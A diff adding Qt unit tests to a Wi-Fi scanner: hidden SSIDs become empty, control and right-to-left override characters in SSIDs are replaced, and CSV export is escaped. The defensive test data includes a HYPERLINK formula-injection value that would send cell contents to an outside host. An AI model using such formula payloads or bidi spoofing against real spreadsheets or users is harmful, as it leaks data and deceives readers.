@@ -54,6 +54,48 @@ private Q_SLOTS:
         QCOMPARE(bss.securityLabel(), QStringLiteral("WPA2-Personal"));
     }
 
+    void hiddenAndHostileSsids()
+    {
+        // Hidden networks pad the SSID with zero bytes: that is no SSID.
+        BssInfo hidden;
+        parseInformationElements(ie(0, {0, 0, 0, 0}), hidden);
+        QVERIFY(hidden.ssid.isEmpty());
+        QVERIFY(ssidFromBytes(QByteArray(8, '\0')).isEmpty());
+
+        // Control and bidi characters must not reach the screen or exports.
+        BssInfo hostile;
+        parseInformationElements(ie(0, {'a', '\n', 0xe2, 0x80, 0xae, 'b'}), hostile); // U+202E RIGHT-TO-LEFT OVERRIDE
+        QCOMPARE(hostile.ssid, QStringLiteral("a\uFFFD\uFFFDb"));
+        QCOMPARE(cleanSsid(QStringLiteral("x\u2028y\u0000")), QStringLiteral("x\uFFFDy\uFFFD"));
+        // Ordinary and emoji SSIDs (with a zero width joiner) stay as they are.
+        const QString emoji = QStringLiteral("Caf\u00e9 \U0001F468\u200D\U0001F469");
+        QCOMPARE(cleanSsid(emoji), emoji);
+    }
+
+    void csvFields_data()
+    {
+        QTest::addColumn<QString>("value");
+        QTest::addColumn<QString>("field");
+        QTest::newRow("plain") << "Office" << "Office";
+        QTest::newRow("empty") << "" << "";
+        QTest::newRow("comma") << "a,b" << "\"a,b\"";
+        QTest::newRow("quote") << "say \"hi\"" << "\"say \"\"hi\"\"\"";
+        QTest::newRow("cr") << "a\rb" << "\"a\rb\"";
+        QTest::newRow("formula") << "=HYPERLINK(\"http://x/?\"&A1)" << "\"'=HYPERLINK(\"\"http://x/?\"\"&A1)\"";
+        QTest::newRow("plus") << "+1" << "'+1";
+        QTest::newRow("minus") << "-1" << "'-1";
+        QTest::newRow("at") << "@SUM(A1)" << "'@SUM(A1)";
+        QTest::newRow("tab") << "\tx" << "'\tx";
+        QTest::newRow("leading cr") << "\rx" << "\"'\rx\"";
+        QTest::newRow("inner equals") << "a=b" << "a=b";
+    }
+    void csvFields()
+    {
+        QFETCH(QString, value);
+        QFETCH(QString, field);
+        QCOMPARE(csvField(value), field);
+    }
+
     void noRoamingFeatures()
     {
         BssInfo bss;
